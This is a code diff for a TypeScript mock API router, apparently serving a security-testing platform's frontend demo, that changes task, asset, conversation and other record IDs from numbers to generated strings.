-      if (taskID && (numericTaskID === undefined || !asset.task_ids.includes(numericTaskID))) return false;
+      if (taskID && !asset.task_ids.includes(taskID)) return false;
       return !dsl || mockAssetMatchesDSL(asset, dsl);
     });
     const limit = Number(q.get("limit") ?? 50);
@@ -1655,7 +1644,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { count: page.length, total: list.length, assets: page };
   }
   if (path === "/assets" && m === "DELETE") {
-    const ids = new Set(Array.isArray(b.ids) ? b.ids.map(Number) : []);
+    const ids = new Set(Array.isArray(b.ids) ? b.ids.map(String) : []);
     let deleted = 0;
     for (let index = mockAssets.length - 1; index >= 0; index--) {
       if (!ids.has(mockAssets[index].id)) continue;
@@ -1666,8 +1655,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "tasks" && seg[2] === "assets" && seg.length === 3 && m === "POST") {
     const task = mockTasks.find((item) => item.id === seg[1]);
-    const numericTaskID = mockTaskAssetID(seg[1]);
-    if (!task || numericTaskID === undefined) throw new Error("Task not found");
+    if (!task) throw new Error("Task not found");
     if (Array.isArray(b.scope)) {
       if (b.scope.length === 0) throw new Error("Enter a valid test scope");
       const rules: CompanyScopeRule[] = b.scope.map((candidate, index) => {
@@ -1701,8 +1689,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       for (const rule of rules) {
         const normalized = normalizeCompanyScopeValue(rule);
         const scope: TaskScopeRow = {
-          id: Date.now() + currentScopes.length,
-          task_id: numericTaskID,
+          id: mockNewID("scope"),
+          task_id: seg[1],
           kind: rule.kind === "domain" ? "root_domain" : rule.kind,
           source: "manual",
           reason: "Manually added by the user on the test assets page",
@@ -1726,11 +1714,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
             ? item.type === type && item.domain === normalized
             : item.type === type && item.ip === normalized,
         );
-        const alreadyLinked = asset?.task_ids.includes(numericTaskID) ?? false;
+        const alreadyLinked = asset?.task_ids.includes(seg[1]) ?? false;
         if (!asset) {
-          const nextID = mockAssets.reduce((max, item) => Math.max(max, item.id), 0) + 1;
           asset = {
-            id: nextID,
+            id: mockNewID("asset"),
             type,
             task_ids: [],
             ...(type === "root_domain" ? { domain: normalized, root_domain: normalized } : { ip: normalized }),
@@ -1740,7 +1727,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         }
         if (alreadyLinked) mutation.assets_existing++;
         else {
-          asset.task_ids.push(numericTaskID);
+          asset.task_ids.push(seg[1]);
           mutation.assets_linked++;
         }
         setMockTaskAssetSource(seg[1], asset.id, {
@@ -1752,7 +1739,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       mockTaskScopes.set(seg[1], currentScopes);
       return mutation;
     }
-    const ids = [...new Set(Array.isArray(b.asset_ids) ? b.asset_ids.map(Number) : [])];
+    const ids = [...new Set(Array.isArray(b.asset_ids) ? b.asset_ids.map(String) : [])];
     const sourceSummary = String(b.source_summary ?? "").trim();
     if (ids.length === 0 || ids.length > 100 || !sourceSummary)
       throw new Error("Select assets and fill in the source note");
@@ -1761,9 +1748,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const mutation: TaskAssetMutation = { requested: ids.length, attached: 0, existing: 0 };
     for (const asset of requestedAssets) {
       if (!asset) continue;
-      if (asset.task_ids.includes(numericTaskID)) mutation.existing++;
+      if (asset.task_ids.includes(seg[1])) mutation.existing++;
       else {
-        asset.task_ids.push(numericTaskID);
+        asset.task_ids.push(seg[1]);
         mutation.attached++;
       }
       setMockTaskAssetSource(seg[1], asset.id, {
@@ -1775,31 +1762,39 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return mutation;
   }
   if (seg[0] === "tasks" && seg[2] === "assets" && seg.length === 4 && m === "DELETE") {
-    const numericTaskID = mockTaskAssetID(seg[1]);
-    const asset = mockAssets.find((item) => item.id === Number(seg[3]));
-    if (numericTaskID === undefined || !asset) throw new Error("Task or asset not found");
-    if (!asset.task_ids.includes(numericTaskID)) throw new Error("The asset is not linked to the current task");
-    asset.task_ids = asset.task_ids.filter((id) => id !== numericTaskID);
+    const taskID = seg[1];
+    const asset = mockAssets.find((item) => item.id === seg[3]);
+    if (!asset) throw new Error("Task or asset not found");
+    if (!asset.task_ids.includes(taskID)) throw new Error("The asset is not linked to the current task");
+    asset.task_ids = asset.task_ids.filter((id) => id !== taskID);
     deleteMockTaskAssetSources(seg[1], asset.id);
     return { detached: asset.id };
   }
   if (seg[0] === "tasks" && seg[2] === "intent-assets" && seg.length === 3 && m === "GET") {
-    let mappings: Array<{ intentID: string; assetID: number; summary: string }> = [];
-    if (seg[1] === "t-acme-web") {
+    let mappings: Array<{ intentID: string; assetID: string; summary: string }> = [];
+    if (seg[1] === "taskacmeweb0001") {
       mappings = [
         {
-          intentID: "i3",
-          assetID: 6,
+          intentID: "node00000000008",
+          assetID: "asset0000000006",
           summary: "Admin-function enumeration intent selected from an earlier subdomain finding",
         },
-        { intentID: "i5", assetID: 3, summary: "Order-API testing intent selected from the API task's goal" },
+        {
+          intentID: "node00000000010",
+          assetID: "asset0000000003",
+          summary: "Order-API testing intent selected from the API task's goal",
+        },
       ];
-    } else if (seg[1] === "t-acme-api") {
+    } else if (seg[1] === "taskacmeapi0001") {
       mappings = [
-        { intentID: "i5", assetID: 3, summary: "Order-API testing intent selected from the API task's goal" },
+        {
+          intentID: "node00000000010",
+          assetID: "asset0000000003",
+          summary: "Order-API testing intent selected from the API task's goal",
+        },
       ];
     }
-    const sourceTaskID = mockTaskAssetID(seg[1]) ?? 0;
+    const sourceTaskID = seg[1];
     const assets: IntentAsset[] = mappings.flatMap((mapping) => {
       const storedAsset = mockAssets.find((item) => item.id === mapping.assetID);
       if (!storedAsset) return [];
@@ -1829,7 +1824,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     if (mockCompanies.some((company) => company.name.toLowerCase() === name.toLowerCase())) {
       throw new Error("Company already exists");
     }
-    const id = mockCompanies.reduce((max, company) => Math.max(max, company.id), 0) + 1;
+    const id = mockNewID("company");
     const scopeResult = mockScopeRows(id, b.scope);
     const company: Company = { id, name, asset_count: 0, scope: scopeResult.rows };
     mockCompanies.push(company);
@@ -1842,7 +1837,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
   }
   if (seg[0] === "companies" && seg[2] === "scope" && m === "POST") {
-    const company = mockCompanies.find((item) => item.id === Number(seg[1]));
+    const company = mockCompanies.find((item) => item.id === seg[1]);
     if (!company) throw new Error("Company not found");
     const reset = b.reset === true;
     const scopeResult = mockScopeRows(company.id, b.scope, reset ? [] : (company.scope ?? []));
@@ -1852,7 +1847,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { added: scopeResult.rows.length, skipped: scopeResult.skipped, invalid: scopeResult.invalid };
   }
   if (seg[0] === "companies" && seg.length === 2 && m === "DELETE") {
-    const id = Number(seg[1]);
+    const id = seg[1];
     const index = mockCompanies.findIndex((item) => item.id === id);
     if (index < 0) throw new Error("Company not found");
     mockCompanies.splice(index, 1);
@@ -1951,7 +1946,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         .filter((item) => ["pending", "running"].includes(item.status) && item.conversation_id != null)
         .map((item) => ({
           id: item.id,
-          finding_id: D.findings[item.finding_id - 1].id,
+          finding_id: item.finding_id,
           conversation_id: item.conversation_id,
           status: item.status,
         })),
@@ -1960,7 +1955,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "retests") {
     const finding = mockFindings.find((item) => item.id === seg[2]);
     if (!finding) throw new Error("Finding not found");
-    const findingID = D.findings.findIndex((item) => item.id === finding.id) + 1;
+    const findingID = finding.id;
     if (m === "GET") return { retests: structuredClone(mockRetests.filter((item) => item.finding_id === findingID)) };
     if (m === "POST") {
       const existing = mockRetests.find(
@@ -1968,7 +1963,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       );
       if (existing) return { retest: structuredClone(existing), created: false };
       const now = new Date().toISOString();
-      const conversationID = mockConversations.reduce((max, item) => Math.max(max, item.id), 0) + 1;
+      const conversationID = mockNewID("convers");
       mockConversations.unshift({
         id: conversationID,
         agent_key: "retester",
@@ -1978,7 +1973,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
         updated_at: now,
       });
       const retest: FindingRetest = {
-        id: mockRetests.length + 1,
+        id: mockNewID("retest"),
         finding_id: findingID,
         conversation_id: conversationID,
         status: "running",
@@ -2024,7 +2019,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     }
     return {
       task_id: finding.task_id,
-      intent_id: `mock-deepen-${Date.now()}`,
+      intent_id: mockNewID("intent"),
       state: "open",
       queued: false,
     };
@@ -2064,9 +2059,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       for (const ref of refs) {
         if (!ref.traffic_id || bindings.some((item) => item.snapshot.source_traffic_id === ref.traffic_id)) continue;
         bindings.push({
-          id: String(++mockBindingSeq),
+          id: mockNewID("binding"),
           finding_id: findingID,
-          snapshot_id: `snap-${ref.traffic_id}`,
+          snapshot_id: mockSnapshotID(ref.traffic_id),
           role: ref.role ?? "supporting",
           note: ref.note ?? "",
           position: bindings.length,
@@ -2166,10 +2161,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (path === "/exploration/intents") {
     if (q.has("page")) {
-      const before = Number(q.get("before") ?? 0);
       const limit = Math.max(1, Number(q.get("limit") ?? 300));
-      let list = mockIntents;
-      if (before > 0) list = list.filter((intent) => Number(intent.id.replace(/\D/g, "") || intent.id) < before);
+      const list = mockIntents;
       return { items: list.slice(0, limit), has_more: list.length > limit };
     }
     return mockIntents;
@@ -2281,26 +2274,26 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { tasks: [...counts].map(([task_id, count]) => ({ task_id, count })) };
   }
   if (seg[0] === "llm" && seg[1] === "records" && seg.length === 3 && m === "GET") {
-    return D.llmRecordDetail(Number(seg[2]), mockLLMRecords);
+    return D.llmRecordDetail(seg[2], mockLLMRecords);
   }
   if (path === "/llm" && m === "GET") return D.llmConfig;
   if (path === "/llm" && m === "POST") return { ok: true };
   if (path === "/llm/test")
     return { ok: true, latency_ms: 128, model: String(b.model ?? "claude-opus-4-8"), reply: "OK" };
   if (path === "/llm/profiles" && m === "GET") return { profiles: D.llmProfiles };
-  if (path === "/llm/profiles" && m === "POST") return { id: Number(b.id) || 3 };
+  if (path === "/llm/profiles" && m === "POST")
+    return { id: typeof b.id === "string" && b.id ? b.id : mockNewID("llmprof") };
   if (path === "/llm/profiles/active") return { ok: true };
   if (path === "/llm/pool" && m === "GET") return D.llmPool;
   if (path === "/llm/pool/reset")
     return { ...D.llmPool, chain: D.llmPool.chain.map((c) => ({ ...c, state: "ok", fails: 0, cooldown_secs: 0 })) };
-  if (seg[0] === "llm" && seg[1] === "profiles" && seg.length === 3 && m === "DELETE")
-    return { deleted: Number(seg[2]) };
+  if (seg[0] === "llm" && seg[1] === "profiles" && seg.length === 3 && m === "DELETE") return { deleted: seg[2] };
 
   // ── agents ──
   if (path === "/agents" && m === "GET") return { agents: D.agents };
   if (path === "/agents" && m === "POST")
     return {
-      id: "9",
+      id: mockNewID("agent"),
       key: String(b.key ?? "custom"),
       name: String(b.name ?? ""),
       role: "custom",
@@ -2333,10 +2326,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const now = new Date().toISOString();
     const title = String(b.title ?? "").trim() || "New conversation";
     const conversation: Conversation = {
-      id: mockConversations.reduce((max, item) => Math.max(max, item.id), 0) + 1,
+      id: mockNewID("convers"),
       agent_key: String(b.agent_key ?? "mainagent"),
       title,
-      llm_profile_id: typeof b.llm_profile_id === "number" ? b.llm_profile_id : undefined,
+      llm_profile_id: typeof b.llm_profile_id === "string" ? b.llm_profile_id : undefined,
       pinned: false,
       created_at: now,
       updated_at: now,
@@ -2345,7 +2338,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return structuredClone(conversation);
   }
   if (seg[0] === "conversations" && seg.length === 2 && m === "PATCH") {
-    const conversation = mockConversations.find((item) => item.id === Number(seg[1]));
+    const conversation = mockConversations.find((item) => item.id === seg[1]);
     if (!conversation) return {};
     if (typeof b.title === "string") conversation.title = b.title.trim();
     if (typeof b.pinned === "boolean") {
@@ -2357,7 +2350,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return structuredClone(conversation);
   }
   if (seg[0] === "conversations" && seg.length === 2 && m === "DELETE") {
-    const id = Number(seg[1]);
+    const id = seg[1];
     stopMockRetest(id);
     const index = mockConversations.findIndex((item) => item.id === id);
     if (index >= 0) mockConversations.splice(index, 1);
@@ -2365,9 +2358,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { deleted: id };
   }
   if (path === "/conversations/delete/batch" && m === "POST") {
-    const ids = Array.isArray(b.ids)
-      ? [...new Set(b.ids.map(Number).filter((id) => Number.isInteger(id) && id > 0))]
-      : [];
+    const ids = Array.isArray(b.ids) ? [...new Set(b.ids.map(String).filter(Boolean))] : [];
     const items = ids.map((id) => {
       const index = mockConversations.findIndex((item) => item.id === id);
       if (index < 0) return { id, ok: false, error: "conversation not found" };
@@ -2379,20 +2370,20 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { items };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && seg.length === 3 && m === "GET") {
-    const items = mockRetestMessages[Number(seg[1])] ?? D.conversationMessages[Number(seg[1])] ?? [];
+    const items = mockRetestMessages[seg[1]] ?? D.conversationMessages[seg[1]] ?? [];
     const running = mockRetests.some(
-      (item) => item.conversation_id === Number(seg[1]) && ["pending", "running"].includes(item.status),
+      (item) => item.conversation_id === seg[1] && ["pending", "running"].includes(item.status),
     );
     return { items, cursor: items.length ? items[items.length - 1].seq : 0, running };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && seg.length === 4) {
-    const msgs = mockRetestMessages[Number(seg[1])] ?? D.conversationMessages[Number(seg[1])] ?? [];
+    const msgs = mockRetestMessages[seg[1]] ?? D.conversationMessages[seg[1]] ?? [];
     const a = msgs.find((x) => x.seq === Number(seg[3]));
     return { detail: a?.detail ?? a?.summary ?? "" };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && m === "POST") return { status: "ok" };
   if (seg[0] === "conversations" && seg[2] === "stop") {
-    stopMockRetest(Number(seg[1]));
+    stopMockRetest(seg[1]);
     return { status: "stopped" };
   }
 
@@ -2403,10 +2394,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
 
   // ── mcp ──
   if (path === "/mcp" && m === "GET") return { servers: D.mcpServers };
-  if (path === "/mcp" && m === "POST") return { id: 3 };
-  if (seg[0] === "mcp" && seg[2] === "tools") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
-  if (seg[0] === "mcp" && seg[2] === "refresh") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
-  if (seg[0] === "mcp" && seg.length === 2 && m === "DELETE") return { deleted: Number(seg[1]) };
+  if (path === "/mcp" && m === "POST") return { id: mockNewID("mcpserv") };
+  if (seg[0] === "mcp" && seg[2] === "tools") return { tools: D.mcpToolsById[seg[1]] ?? [] };
+  if (seg[0] === "mcp" && seg[2] === "refresh") return { tools: D.mcpToolsById[seg[1]] ?? [] };
+  if (seg[0] === "mcp" && seg.length === 2 && m === "DELETE") return { deleted: seg[1] };
 
   // ── scopesentry (demo: not configured) ──
   if (path === "/sync/scopesentry/status")
@@ -2437,7 +2428,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/intercept/pending" && m === "GET")
     return { pending: mockInterceptHistory.filter((r) => r.status === "pending") };
   if (seg[0] === "intercept" && seg[1] === "pending" && seg[3] === "decide") {
-    const id = Number(seg[2]);
+    const id = seg[2];
     const row = mockInterceptHistory.find((r) => r.id === id) ?? mockInterceptPending.find((r) => r.id === id);
     if (row?.status !== "pending")
       throw new Error("The approval was already handled or does not exist; refresh the records");
@@ -2454,12 +2445,12 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return { ok: true };
   }
   if (seg[0] === "intercept" && seg[1] === "history" && seg.length === 3) {
-    const row = mockInterceptHistory.find((r) => r.id === Number(seg[2]));
+    const row = mockInterceptHistory.find((r) => r.id === seg[2]);
     if (!row) throw new Error("Approval record not found");
     return { ...row, audit: mockInterceptDetails[row.id] ?? null };
   }
   if (seg[0] === "intercept" && seg[1] === "pending" && seg.length === 3 && m === "GET")
-    return mockInterceptPending.find((p) => p.id === Number(seg[2])) ?? null;
+    return mockInterceptPending.find((p) => p.id === seg[2]) ?? null;
   if (path === "/intercept/history" || (seg[0] === "intercept" && seg[1] === "task")) {
     const status = q.get("status") || "";
     const decisionSource = q.get("decision_source") || "";
@@ -2492,7 +2483,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/intercept/judge" && m === "GET")
     return {
       enabled: false,
-      profile_id: 0,
+      profile_id: "",
       prompt: "",
       timeout_seconds: 15,
       fail_action: "allow",
